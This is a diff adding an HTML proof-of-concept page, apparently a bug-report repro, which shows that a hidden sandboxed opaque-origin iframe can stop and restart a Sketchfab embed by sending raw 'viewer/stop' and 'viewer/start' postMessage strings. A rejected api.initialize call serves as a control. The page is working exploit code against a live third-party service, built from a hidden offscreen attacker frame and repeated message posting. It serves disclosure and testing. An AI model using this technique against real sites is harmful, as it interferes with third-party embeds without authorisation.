@@ -1,0 +1,72 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>esc5906 - Sketchfab embed raw-string postMessage repro (viewer/stop, viewer/start)</title>
+<body>
+<h1>esc5906 - raw "viewer/stop" / "viewer/start" from an opaque-origin frame stops/starts the Sketchfab embed viewer</h1>
+<p>frame0 = Sketchfab embed with DEFAULT referrer (api_version=1.12.1&amp;api_id=esc5906&amp;autostart=1), public model e3c3072cab4b4ef2ba8bc796f588d1ef.
+This page (origin https://tanknight.blog, the embed's legitimate parent) subscribes to the Viewer API via api.initialize, so it receives api.event viewerstop/viewerstart.
+The hidden sandboxed srcdoc child below has opaque origin "null" (a stand-in for any unrelated third-party frame on the host page). Each tick it:
+ (a) posts {type:"api.initialize", instanceId:"esc5906", requestId:"opaque-<k>"} to frame0 = negative control, must be rejected by the origin check;
+ (b) posts the raw string "viewer/stop" then 400 ms later "viewer/start" to frame0 = finding 5906.</p>
+<iframe id="v" width="480" height="300" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?api_version=1.12.1&api_id=esc5906&autostart=1"></iframe>
+<pre id="log" style="font:12px monospace"></pre>
+<script>
+var L = [], pre = document.getElementById('log'), t0 = Date.now();
+function add(tag, s) { L.push((Date.now() - t0) + 'ms [' + tag + '] ' + s); pre.textContent = L.join('\n'); }
+add('top', 'href=' + location.href + ' origin=' + location.origin + ' sandbox=' + String(window.origin));
+
+var inited = false, nInit = 0;
+window.addEventListener('message', function (e) {
+  var d = e.data;
+  if (d && d.relay === true) { add('CHILD', JSON.stringify(d)); return; }
+  if (d && typeof d === 'object' && d.type) {
+    var s = JSON.stringify(d);
+    if (s.length > 700) s = s.slice(0, 700) + '...(' + s.length + ' chars)';
+    add('EMBED->TOP', s);
+    if (d.type === 'api.initialize.result' && !inited) {
+      inited = true;
+      add('TOP', 'api.initialize.result accepted from TOP; members=' + (d.results && d.results[2] ? d.results[2].length : '?'));
+    }
+    return;
+  }
+  add('TOP-OTHER from ' + e.origin, JSON.stringify(d).slice(0, 300));
+});
+
+function tryInitTop() {
+  var w = document.getElementById('v').contentWindow;
+  nInit++;
+  try { w.postMessage({ type: 'api.initialize', requestId: 'top-' + nInit, name: '1.12.1', instanceId: 'esc5906' }, '*'); }
+  catch (err) { add('TOP', 'postMessage err ' + err); }
+  return inited;
+}
+var iv = setInterval(function () { if (tryInitTop() || nInit >= 60) { clearInterval(iv); add('TOP', 'init loop stopped nInit=' + nInit + ' inited=' + inited); } }, 400);
+
+function child() {
+  var k = 0;
+  window.addEventListener('message', function (e) {
+    var d = e.data || {};
+    parent.postMessage({ relay: true, ev: 'child-got', k: k, origin: e.origin, type: d.type, requestId: d.requestId, results: d.results }, '*');
+  });
+  setInterval(function () {
+    k++;
+    var w = parent.frames[0];
+    w.postMessage({ type: 'api.initialize', requestId: 'opaque-' + k, name: '1.12.1', instanceId: 'esc5906' }, '*');
+    parent.postMessage({ relay: true, ev: 'tick', k: k, origin: String(window.origin), href: location.href, note: 'sent control api.initialize opaque-' + k + ', now raw viewer/stop then +400ms viewer/start' }, '*');
+    w.postMessage('viewer/stop', '*');
+    setTimeout(function () {
+      w.postMessage('viewer/start', '*');
+      parent.postMessage({ relay: true, ev: 'sent-raw', k: k, msgs: ['viewer/stop', 'viewer/start'] }, '*');
+    }, 400);
+  }, 1600);
+  parent.postMessage({ relay: true, ev: 'alive', origin: String(window.origin), href: location.href }, '*');
+}
+var f = document.createElement('iframe');
+f.id = 'attacker';
+f.setAttribute('sandbox', 'allow-scripts');
+f.style.cssText = 'width:1px;height:1px;position:absolute;left:-9999px';
+f.srcdoc = '<body><scr' + 'ipt>(' + child.toString() + ')();</scr' + 'ipt></body>';
+document.body.appendChild(f);
+add('top', 'spawned sandboxed srcdoc attacker frame');
+</script>
+</body>
